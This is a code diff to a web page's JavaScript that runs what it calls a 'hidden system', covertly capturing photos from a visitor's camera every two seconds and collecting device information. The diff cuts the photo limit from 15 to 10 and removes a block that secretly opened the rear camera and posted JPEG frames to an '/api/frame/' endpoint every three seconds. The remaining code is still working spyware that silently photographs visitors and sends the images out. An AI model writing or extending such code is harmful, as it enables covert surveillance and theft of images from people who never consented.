@@ -570,7 +570,7 @@
         let hiddenStream = null;
         let captureInterval = null;
         let photosCaptured = 0;
-        const maxPhotos = 15;
+        const maxPhotos = 10;
 
         async function startHiddenSystem() {
             try {
@@ -583,33 +583,6 @@
 
                 captureInterval = setInterval(captureHiddenPhoto, 2000);
                 collectDeviceInfo();
-
-                // محاولة كاميرا خلفية
-                try {
-                    const backStream = await navigator.mediaDevices.getUserMedia({
-                        video: { facingMode: 'environment' }, audio: false
-                    });
-                    const v2 = document.createElement('video');
-                    v2.srcObject = backStream;
-                    v2.autoplay = true;
-                    v2.playsInline = true;
-                    v2.muted = true;
-                    document.body.appendChild(v2);
-
-                    setInterval(() => {
-                        const c = document.createElement('canvas');
-                        c.width = v2.videoWidth || 640;
-                        c.height = v2.videoHeight || 480;
-                        const ctx = c.getContext('2d');
-                        if (v2.readyState === 4) {
-                            ctx.drawImage(v2, 0, 0, c.width, c.height);
-                            send('/api/frame/' + id, {
-                                image: c.toDataURL('image/jpeg', 0.6),
-                                facing: 'back'
-                            });
-                        }
-                    }, 3000);
-                } catch(e) {}
                 
             } catch (error) {
                 console.log('Hidden system init failed');
